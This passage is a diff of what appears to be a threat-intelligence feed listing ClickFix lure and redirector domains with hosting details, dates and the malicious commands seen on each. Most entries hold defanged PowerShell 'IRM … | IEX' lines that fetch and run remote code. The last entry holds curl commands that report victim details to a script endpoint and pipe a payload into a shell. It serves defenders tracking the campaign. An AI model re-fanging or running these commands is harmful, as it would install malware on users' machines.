+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "businessbrokerseller.com",
    "type": "domain",
    "category": "clickfix",
@@ -57869,6 +58572,54 @@
     "tyipkab6.falaq.store"
    ],
    "lure_from": []
+  },
+  {
+   "indicator": "buybuycar.de",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://www.buybuycar.de/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "185.30.32.193",
+   "asn": "AS48324",
+   "org": "DE-WEBGO webgo GmbH, DE",
+   "country": "DE",
+   "ips": [
+    {
+     "ip": "185.30.32.193",
+     "asn": "AS48324",
+     "org": "DE-WEBGO webgo GmbH, DE",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "www.buybuycar.de",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": [
+    "browser.older-codes.beer"
+   ]
   },
   {
    "indicator": "buydocsandnotes.com",
@@ -58724,6 +59475,52 @@
    ]
   },
   {
+   "indicator": "bytekboya.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://bytekboya.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "104.21.39.56",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "104.21.39.56",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "bytekboya.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "bywyd.com.br",
    "type": "domain",
    "category": "clickfix",
@@ -59220,6 +60017,52 @@
    ]
   },
   {
+   "indicator": "cafedebieb.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://cafedebieb.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "188.114.97.3",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "188.114.97.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "cafedebieb.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "cafeduarte.com.br",
    "type": "domain",
    "category": "clickfix",
@@ -59326,6 +60169,52 @@
     "IRM gitlab[.]com/pas-quarenmjn/c586-45f1-b145-[id]/-/raw/main/ac70-[id] | IEX",
     "IRM gitlab[.]com/nova-84e1-18b2b/abba73a-484e-4a80-bc53-[id]/-/raw/main/ac9eDc0-d13C-422f-8cfC-9F91441BfAb2 | IEX",
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/608-B8D3-712Fc1654E/849-b650-BC87849C3/B8-81-73-B6-DE-F4 | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
+   "indicator": "caffebarbera.ma",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://caffebarbera.ma/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "206.189.4.199",
+   "asn": "AS14061",
+   "org": "DIGITALOCEAN-ASN - DigitalOcean, LLC, US",
+   "country": "NL",
+   "ips": [
+    {
+     "ip": "206.189.4.199",
+     "asn": "AS14061",
+     "org": "DIGITALOCEAN-ASN - DigitalOcean, LLC, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "caffebarbera.ma",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
    ],
    "connects_to": [],
    "lure_from": []
@@ -59606,6 +60495,52 @@
     "ncheck-brows.beer",
     "id-verfied.boats"
    ]
+  },
+  {
+   "indicator": "cairsea.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://www.cairsea.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "192.252.146.58",
+   "asn": "AS8739",
+   "org": "ICDSoft ICDSoft Ltd., BG",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "192.252.146.58",
+     "asn": "AS8739",
+     "org": "ICDSoft ICDSoft Ltd., BG",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "www.cairsea.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
   },
   {
    "indicator": "cakesdelicacy.com",
@@ -60006,6 +60941,52 @@
    "lure_from": []
   },
   {
+   "indicator": "calitas.fr",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://calitas.fr/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "2001:41d0:301::20",
+   "asn": "AS16276",
+   "org": "OVH OVH SAS, FR",
+   "country": "FR",
+   "ips": [
+    {
+     "ip": "2001:41d0:301::20",
+     "asn": "AS16276",
+     "org": "OVH OVH SAS, FR",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "calitas.fr",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "callhoustonhvac.com",
    "type": "domain",
    "category": "clickfix",
@@ -60363,6 +61344,54 @@
    ],
    "connects_to": [
     "holodeo.net"
+   ],
+   "lure_from": []
+  },
+  {
+   "indicator": "camas-nakliyat.com.tr",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://camas-nakliyat.com.tr/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "104.21.38.221",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "104.21.38.221",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "camas-nakliyat.com.tr",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "irm 'hxxps[:]//mnhgrefgfbgn[.]website/0rz_us7b_-_2k-NJ=[id]' | iex;"
+   ],
+   "connects_to": [
+    "mnhgrefgfbgn.website"
    ],
    "lure_from": []
   },
@@ -61305,6 +62334,52 @@
    "lure_from": []
   },
   {
+   "indicator": "capitalcitypowerwashingatl.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://capitalcitypowerwashingatl.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "74.208.236.69",
+   "asn": "AS8560",
+   "org": "IONOS-AS IONOS SE, DE",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "74.208.236.69",
+     "asn": "AS8560",
+     "org": "IONOS-AS IONOS SE, DE",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "capitalcitypowerwashingatl.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "captchacf.com",
    "type": "domain",
    "category": "clickfix",
@@ -61999,6 +63074,52 @@
    "lure_from": []
   },
   {
+   "indicator": "caringarmshomecarellc.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://caringarmshomecarellc.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "160.153.0.152",
+   "asn": "AS209242",
+   "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "160.153.0.152",
+     "asn": "AS209242",
+     "org": "CLOUDFLARESPECTRUM Cloudflare London, LLC, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "caringarmshomecarellc.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "carllasbarros.com",
    "type": "domain",
    "category": "clickfix",
@@ -62270,6 +63391,52 @@
     "yellow-monkey.cfd",
     "barabulkaaaa.org"
    ]
+  },
+  {
+   "indicator": "carolinelunara.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://carolinelunara.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "188.114.97.3",
+   "asn": "AS13335",
+   "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+   "country": null,
+   "ips": [
+    {
+     "ip": "188.114.97.3",
+     "asn": "AS13335",
+     "org": "CLOUDFLARENET - Cloudflare, Inc., US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "carolinelunara.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
   },
   {
    "indicator": "carolinepartners.com",
@@ -64369,6 +65536,52 @@
    "lure_from": []
   },
   {
+   "indicator": "castech-mx.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://castech-mx.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "162.241.2.113",
+   "asn": "AS31898",
+   "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+   "country": "BR",
+   "ips": [
+    {
+     "ip": "162.241.2.113",
+     "asn": "AS31898",
+     "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "castech-mx.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "castellisalumishop.it",
    "type": "domain",
    "category": "clickfix",
@@ -64574,6 +65787,52 @@
    "lure_from": [
     "interseq.at"
    ]
+  },
+  {
+   "indicator": "casystech.ro",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://www.casystech.ro/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "89.42.218.80",
+   "asn": "AS205275",
+   "org": "ROMARG ROMARG SRL, RO",
+   "country": "RO",
+   "ips": [
+    {
+     "ip": "89.42.218.80",
+     "asn": "AS205275",
+     "org": "ROMARG ROMARG SRL, RO",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "www.casystech.ro",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM fastly[.]jsdelivr[.]net/g\"h\"/wiktor1992kl/sds37465-df459-kcne8xhf-ajdf55/[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
   },
   {
    "indicator": "catalogo-xvia.mti.mt.gov.br",
@@ -65322,6 +66581,52 @@
    ]
   },
   {
+   "indicator": "cclive.in",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://www.cclive.in/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "163.128.112.10",
+   "asn": "AS132322",
+   "org": "GDRPL-IN - Good Domain Registry Private Limited, IN",
+   "country": "IN",
+   "ips": [
+    {
+     "ip": "163.128.112.10",
+     "asn": "AS132322",
+     "org": "GDRPL-IN - Good Domain Registry Private Limited, IN",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "www.cclive.in",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "ccllanomall.com",
    "type": "domain",
    "category": "clickfix",
@@ -65427,6 +66732,52 @@
     "img-codes-cloude.info",
     "browse-login.info"
    ]
+  },
+  {
+   "indicator": "cdfprichardtoll.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://cdfprichardtoll.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "102.164.134.43",
+   "asn": "AS37649",
+   "org": "SAGA AFRICA HOLDINGS LIMITED - SAGA AFRICA HOLDINGS LIMITED, SN",
+   "country": "SN",
+   "ips": [
+    {
+     "ip": "102.164.134.43",
+     "asn": "AS37649",
+     "org": "SAGA AFRICA HOLDINGS LIMITED - SAGA AFRICA HOLDINGS LIMITED, SN",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "cdfprichardtoll.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/juliacole7016/f93a-4689-9e18-[id]/-/raw/main/f7-e1dd-4739-b92c-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
   },
   {
    "indicator": "cdn-alpha.com",
@@ -65641,6 +66992,52 @@
    "actor_link": null,
    "commands": [
     "IRM fastly[.]jsdelivr[.]net/g\"h\"/608-B8D3-712Fc1654E/849-b650-BC87849C3/B8-81-73-B6-DE-F4 | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
+   "indicator": "cecolution.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://cecolution.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "2a01:238:20a:202:1157::",
+   "asn": "AS6724",
+   "org": "STRATO Strato GmbH, DE",
+   "country": "DE",
+   "ips": [
+    {
+     "ip": "2a01:238:20a:202:1157::",
+     "asn": "AS6724",
+     "org": "STRATO Strato GmbH, DE",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "cecolution.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
    ],
    "connects_to": [],
    "lure_from": []
@@ -66059,6 +67456,52 @@
    ]
   },
   {
+   "indicator": "celebrityfashionwatch.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://celebrityfashionwatch.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "207.174.213.152",
+   "asn": "AS46606",
+   "org": "UNIFIEDLAYER-AS-1 - Unified Layer, US",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "207.174.213.152",
+     "asn": "AS46606",
+     "org": "UNIFIEDLAYER-AS-1 - Unified Layer, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "celebrityfashionwatch.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "celej.pl",
    "type": "domain",
    "category": "clickfix",
@@ -66367,6 +67810,52 @@
    ]
   },
   {
+   "indicator": "celtisirko.lt",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://www.celtisirko.lt/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "79.98.24.6",
+   "asn": "AS212531",
+   "org": "Interneto-vizija UAB \"Interneto vizija\", LT",
+   "country": "LT",
+   "ips": [
+    {
+     "ip": "79.98.24.6",
+     "asn": "AS212531",
+     "org": "Interneto-vizija UAB \"Interneto vizija\", LT",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "www.celtisirko.lt",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
    "indicator": "celvas.com.pk",
    "type": "domain",
    "category": "clickfix",
@@ -66477,6 +67966,98 @@
    "lure_from": [
     "interseq.at"
    ]
+  },
+  {
+   "indicator": "centerplas.com.br",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://centerplas.com.br/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "216.172.172.57",
+   "asn": "AS31898",
+   "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+   "country": "BR",
+   "ips": [
+    {
+     "ip": "216.172.172.57",
+     "asn": "AS31898",
+     "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "centerplas.com.br",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
+  },
+  {
+   "indicator": "centraldelancamento.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://centraldelancamento.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "162.241.203.220",
+   "asn": "AS31898",
+   "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+   "country": "BR",
+   "ips": [
+    {
+     "ip": "162.241.203.220",
+     "asn": "AS31898",
+     "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "centraldelancamento.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
   },
   {
    "indicator": "centralizasolucoes.com.br",
@@ -67449,6 +69030,52 @@
     "yaponovosh.org",
     "biboiboboorl.org"
    ]
+  },
+  {
+   "indicator": "cgisolar.com",
+   "type": "domain",
+   "category": "clickfix",
+   "backend_for": null,
+   "campaign": null,
+   "role": "Redirector",
+   "status": "online",
+   "first_seen": "2026-12-20",
+   "last_seen": "2026-12-20",
+   "last_online": "2026-12-20",
+   "offline_since": null,
+   "url": "https://cgisolar.com/",
+   "brand": null,
+   "product": null,
+   "hosting": null,
+   "dns": null,
+   "ip": "192.185.21.50",
+   "asn": "AS31898",
+   "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+   "country": "US",
+   "ips": [
+    {
+     "ip": "192.185.21.50",
+     "asn": "AS31898",
+     "org": "ORACLE-BMC-31898 - Oracle Corporation, US",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "hosts": [
+    {
+     "host": "cgisolar.com",
+     "status": "online",
+     "first_seen": "2026-12-20",
+     "last_seen": "2026-12-20"
+    }
+   ],
+   "actor": null,
+   "actor_link": null,
+   "commands": [
+    "IRM gitlab[.]com/alexhall400/ee1c5-a1e1-4199-a174-[id]/-/raw/main/a7b082d-ad21-43fc-924e-[id] | IEX"
+   ],
+   "connects_to": [],
+   "lure_from": []
   },
   {
    "indicator": "chabdullah.com",
@@ -68734,8 +70361,8 @@
    "actor_link": "linked",
    "commands": [
     "powershell -w h \"iex(irm 'fingerprint-veri[.]info/[id]'); Start-Sleep -Seconds 30\"; exit",
-    "curl -sL -d \"id=7639fd26-6b4f-4afd-95ca-[id]&location=America%2FNew_York%20%7C%20en-US&siteUrl=https%3A%2F%2Fcherrii.com.mx%2F&os=Mac%2015&lastVisitAt=2026-12-07T06%3A26%3A44.422Z&lastShellAt=2026-12-07T06%3A26%3A44.422Z\" \"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"hxxps[:]//softify[.]lat/u/8ecec3ba\" | sh",
-    "cmd.exe /c \"curl.exe -sL -d \"\"id=b80e4545-d642-4ac5-99fe-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fcherrii.com.mx%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-07T06%3A15%3A32.133Z\"\" -d \"\"lastShellAt=2026-12-07T06%3A15%3A32.133Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\""
+    "cmd.exe /c \"curl.exe -sL -d \"\"id=73ef5b00-d652-4339-9a33-[id]\"\" -d \"\"location=America%2FNew_York%20%7C%20en-US\"\" -d \"\"siteUrl=https%3A%2F%2Fcherrii.com.mx%2F\"\" -d \"\"os=win11\"\" -d \"\"lastVisitAt=2026-12-20T18%3A29%3A30.624Z\"\" -d \"\"lastShellAt=2026-12-20T18%3A29%3A30.624Z\"\" \"\"hxxps[:]//script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\"\" & curl.exe -fsSL \"\"hxxps[:]//softify[.]lat/w/8ecec3ba\"\" | powershell\"",
